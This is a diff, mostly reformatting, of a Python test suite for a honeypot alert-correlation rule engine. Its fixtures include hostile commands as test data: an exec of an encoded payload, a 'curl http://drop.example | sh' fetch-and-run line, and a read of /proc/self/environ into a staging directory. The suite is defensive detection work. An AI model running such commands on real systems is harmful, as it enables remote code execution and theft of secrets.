@@ -15,6 +15,7 @@ Three groups:
    because it trips 5+ distinct rule categories -- the actual point of
    correlating before scoring.
 """
+
 import sys
 import unittest
 from pathlib import Path
@@ -50,8 +51,12 @@ class TestIndividualRules(unittest.TestCase):
     def test_encoded_execution_requires_both_exec_and_verified_decode(self):
         import base64
         import gzip
+
         blob = base64.b64encode(gzip.compress(b"id")).decode()
-        raw = {"eventid": "cowrie.command.input", "input": f"python3 -c \"exec(gzip.decompress(base64.b64decode('{blob}')))\""}
+        raw = {
+            "eventid": "cowrie.command.input",
+            "input": f"python3 -c \"exec(gzip.decompress(base64.b64decode('{blob}')))\"",
+        }
         self.assertIsNotNone(cr.rule_encoded_execution(raw))
 
     def test_encoded_execution_ignores_exec_without_decodable_payload(self):
@@ -64,8 +69,12 @@ class TestIndividualRules(unittest.TestCase):
         # not just the human-readable reason string.
         import base64
         import gzip
+
         blob = base64.b64encode(gzip.compress(b"id")).decode()
-        raw = {"eventid": "cowrie.command.input", "input": f"python3 -c \"exec(gzip.decompress(base64.b64decode('{blob}')))\""}
+        raw = {
+            "eventid": "cowrie.command.input",
+            "input": f"python3 -c \"exec(gzip.decompress(base64.b64decode('{blob}')))\"",
+        }
         match = cr.rule_encoded_execution(raw)
         self.assertTrue(match.decode_chain)
         self.assertEqual(match.decode_chain[0].transform, "base64")
@@ -82,7 +91,11 @@ class TestIndividualRules(unittest.TestCase):
         # bounded_decode's iterative peeling at this layer (b"helloworld"
         # alone would itself be valid base64 and get peeled into noise,
         # correctly failing the verified-decode bar).
-        raw = {"src_ip": "10.0.0.5", "dest_ip": "8.8.8.8", "payload_printable": "GET /x?data=aGVsbG8gd29ybGQh HTTP/1.1"}
+        raw = {
+            "src_ip": "10.0.0.5",
+            "dest_ip": "8.8.8.8",
+            "payload_printable": "GET /x?data=aGVsbG8gd29ybGQh HTTP/1.1",
+        }
         match = cr.rule_encoded_egress_external(raw)
         self.assertIsNotNone(match)
         self.assertEqual(len(match.decode_chain), 1)
@@ -104,13 +117,22 @@ class TestIndividualRules(unittest.TestCase):
         self.assertIsNone(cr.rule_encoded_egress_external(raw))
 
     def test_encoded_egress_external_ignores_long_hex_hash(self):
-        raw = {"src_ip": "192.0.2.60", "dest_ip": "198.51.100.9", "payload_printable": "sha256=" + "a" * 64 + " done"}
+        raw = {
+            "src_ip": "192.0.2.60",
+            "dest_ip": "198.51.100.9",
+            "payload_printable": "sha256=" + "a" * 64 + " done",
+        }
         self.assertIsNone(cr.rule_encoded_egress_external(raw))
 
     def test_encoded_egress_external_still_fires_on_base64_of_text(self):
         import base64 as _b64
+
         encoded = _b64.b64encode(b"curl http://drop.example | sh").decode()
-        raw = {"src_ip": "192.0.2.60", "dest_ip": "198.51.100.9", "payload_printable": f"data={encoded} end"}
+        raw = {
+            "src_ip": "192.0.2.60",
+            "dest_ip": "198.51.100.9",
+            "payload_printable": f"data={encoded} end",
+        }
         match = cr.rule_encoded_egress_external(raw)
         self.assertIsNotNone(match)
         self.assertIn("base64", [step.transform for step in match.decode_chain])
@@ -120,9 +142,18 @@ class TestIndividualRules(unittest.TestCase):
         decode step -- provenance shown to operators must never claim a
         decode that didn't happen."""
         import base64 as _b64
+
         events = [
-            {"src_ip": "192.0.2.60", "dest_ip": "198.51.100.9", "payload_printable": f"data={_b64.b64encode(b'exfil text').decode()}"},
-            {"src_ip": "192.0.2.50", "dest_ip": "198.51.100.53", "dns": {"rrname": "pmrgcy3dn52w45c7nfsceor.corpus-example.test"}},
+            {
+                "src_ip": "192.0.2.60",
+                "dest_ip": "198.51.100.9",
+                "payload_printable": f"data={_b64.b64encode(b'exfil text').decode()}",
+            },
+            {
+                "src_ip": "192.0.2.50",
+                "dest_ip": "198.51.100.53",
+                "dns": {"rrname": "pmrgcy3dn52w45c7nfsceor.corpus-example.test"},
+            },
         ]
         for raw in events:
             match = cr.rule_encoded_egress_external(raw)
@@ -144,18 +175,33 @@ class TestIndividualRules(unittest.TestCase):
         self.assertIsNone(cr.rule_privileged_container_create(raw))
 
     def test_broad_scope_identity_token_matches_admin_scope_unnamed_actor(self):
-        raw = {"event": "token_mint_attempt", "requested_scope": "cluster-admin", "requested_ttl_hours": 24, "actor": "unknown"}
+        raw = {
+            "event": "token_mint_attempt",
+            "requested_scope": "cluster-admin",
+            "requested_ttl_hours": 24,
+            "actor": "unknown",
+        }
         self.assertIsNotNone(cr.rule_broad_scope_identity_token(raw))
 
     def test_broad_scope_identity_token_ignores_narrow_named_request(self):
-        raw = {"event": "token_mint", "requested_scope": "introspection", "requested_ttl_hours": 1, "actor": "admin"}
+        raw = {
+            "event": "token_mint",
+            "requested_scope": "introspection",
+            "requested_ttl_hours": 1,
+            "actor": "admin",
+        }
         self.assertIsNone(cr.rule_broad_scope_identity_token(raw))
 
     def test_broad_scope_identity_token_ignores_admin_scope_from_named_actor(self):
         # A named, legitimate operator requesting a broad scope isn't
         # itself suspicious -- the actor check is what matters, same
         # reasoning as rule_scm_write_unexpected_actor.
-        raw = {"event": "token_mint", "requested_scope": "admin", "requested_ttl_hours": 1, "actor": "admin"}
+        raw = {
+            "event": "token_mint",
+            "requested_scope": "admin",
+            "requested_ttl_hours": 1,
+            "actor": "admin",
+        }
         self.assertIsNone(cr.rule_broad_scope_identity_token(raw))
 
     def test_covert_mesh_enrollment_matches_process_args(self):
@@ -167,7 +213,11 @@ class TestIndividualRules(unittest.TestCase):
         self.assertIsNotNone(cr.rule_covert_mesh_enrollment(raw))
 
     def test_internal_connector_enumeration_matches_unnamed_actor(self):
-        raw = {"event": "api_request", "endpoint": "/internal/connectors/catalog", "actor": "unknown"}
+        raw = {
+            "event": "api_request",
+            "endpoint": "/internal/connectors/catalog",
+            "actor": "unknown",
+        }
         self.assertIsNotNone(cr.rule_internal_connector_enumeration(raw))
 
     def test_scm_write_unexpected_actor_matches_token_mint(self):
@@ -175,7 +225,11 @@ class TestIndividualRules(unittest.TestCase):
         self.assertIsNotNone(cr.rule_scm_write_unexpected_actor(raw))
 
     def test_scm_write_unexpected_actor_ignores_dependabot(self):
-        raw = {"event": "pull_request_opened", "actor": "dependabot[bot]", "triggers_workflow": True}
+        raw = {
+            "event": "pull_request_opened",
+            "actor": "dependabot[bot]",
+            "triggers_workflow": True,
+        }
         self.assertIsNone(cr.rule_scm_write_unexpected_actor(raw))
 
     def test_staged_payload_reference_matches(self):
@@ -185,7 +239,10 @@ class TestIndividualRules(unittest.TestCase):
     def test_evaluate_event_returns_every_match_not_just_first(self):
         # A command that's both a sensitive-path read *and* references the
         # staging directory should trip both rules.
-        raw = {"eventid": "cowrie.command.input", "input": "cat /proc/self/environ > /tmp/staged/out"}
+        raw = {
+            "eventid": "cowrie.command.input",
+            "input": "cat /proc/self/environ > /tmp/staged/out",
+        }
         matches = cr.evaluate_event(raw)
         rule_names = {m.rule for m in matches}
         self.assertIn("sensitive-path-read", rule_names)
@@ -241,7 +298,9 @@ class TestFullCorpusMatchesGroundTruth(unittest.TestCase):
             actual = e["expected_findings"]["should_escalate"]
             if predicted != actual:
                 mismatches.append((e["event_id"], predicted, actual, [m.rule for m in matches]))
-        self.assertEqual(mismatches, [], f"{len(mismatches)} event(s) disagree with their own ground truth")
+        self.assertEqual(
+            mismatches, [], f"{len(mismatches)} event(s) disagree with their own ground truth"
+        )
 
     def test_no_benign_event_ever_matches_a_rule(self):
         # Stronger than the aggregate check above: specifically confirms
@@ -250,13 +309,19 @@ class TestFullCorpusMatchesGroundTruth(unittest.TestCase):
         for e in self.events:
             if e["is_benign"]:
                 matches = cr.evaluate_event(e["raw"])
-                self.assertEqual(matches, [], f"{e['event_id']} is benign but matched: {[m.rule for m in matches]}")
+                self.assertEqual(
+                    matches,
+                    [],
+                    f"{e['event_id']} is benign but matched: {[m.rule for m in matches]}",
+                )
 
     def test_every_non_benign_event_matches_at_least_one_rule(self):
         for e in self.events:
             if not e["is_benign"] and e["expected_findings"]["should_escalate"]:
                 matches = cr.evaluate_event(e["raw"])
-                self.assertGreater(len(matches), 0, f"{e['event_id']} should escalate but matched nothing")
+                self.assertGreater(
+                    len(matches), 0, f"{e['event_id']} should escalate but matched nothing"
+                )
 
 
 class TestCampaignSeverity(unittest.TestCase):
@@ -334,14 +399,26 @@ class TestBreadcrumbFollowed(unittest.TestCase):
         # mention "bastion02" is a reference, not a followed breadcrumb --
         # the attacker never actually shows up on beelzebub.
         events_by_id = {
-            "e1": {"raw": {"eventid": "cowrie.command.input", "input": "cat internal-services.txt", "sensor": "cowrie"}},
+            "e1": {
+                "raw": {
+                    "eventid": "cowrie.command.input",
+                    "input": "cat internal-services.txt",
+                    "sensor": "cowrie",
+                }
+            },
         }
         matches = {"e1": cr.evaluate_event(events_by_id["e1"]["raw"])}
         self.assertIsNone(cr.campaign_breadcrumb_followed(["e1"], events_by_id, matches))
 
     def test_reference_then_reaching_target_sensor_matches(self):
         events_by_id = {
-            "e1": {"raw": {"eventid": "cowrie.command.input", "input": "ssh bastion02", "sensor": "cowrie"}},
+            "e1": {
+                "raw": {
+                    "eventid": "cowrie.command.input",
+                    "input": "ssh bastion02",
+                    "sensor": "cowrie",
+                }
+            },
             "e2": {"raw": {"sensor": "beelzebub", "src_ip": "203.0.113.9"}},
         }
         matches = {eid: cr.evaluate_event(events_by_id[eid]["raw"]) for eid in ("e1", "e2")}
@@ -356,7 +433,13 @@ class TestBreadcrumbFollowed(unittest.TestCase):
         # breadcrumb is unrelated activity, not evidence of following it.
         events_by_id = {
             "e1": {"raw": {"sensor": "beelzebub", "src_ip": "203.0.113.9"}},
-            "e2": {"raw": {"eventid": "cowrie.command.input", "input": "ssh bastion02", "sensor": "cowrie"}},
+            "e2": {
+                "raw": {
+                    "eventid": "cowrie.command.input",
+                    "input": "ssh bastion02",
+                    "sensor": "cowrie",
+                }
+            },
         }
         matches = {eid: cr.evaluate_event(events_by_id[eid]["raw"]) for eid in ("e1", "e2")}
         self.assertIsNone(cr.campaign_breadcrumb_followed(["e1", "e2"], events_by_id, matches))
@@ -366,7 +449,13 @@ class TestBreadcrumbFollowed(unittest.TestCase):
         # up on elasticpot afterward is unrelated, not a followed
         # breadcrumb for THIS reference.
         events_by_id = {
-            "e1": {"raw": {"eventid": "cowrie.command.input", "input": "cat /etc/hosts | grep dc01", "sensor": "cowrie"}},
+            "e1": {
+                "raw": {
+                    "eventid": "cowrie.command.input",
+                    "input": "cat /etc/hosts | grep dc01",
+                    "sensor": "cowrie",
+                }
+            },
             "e2": {"raw": {"sensor": "elasticpot", "src_ip": "203.0.113.9"}},
         }
         matches = {eid: cr.evaluate_event(events_by_id[eid]["raw"]) for eid in ("e1", "e2")}
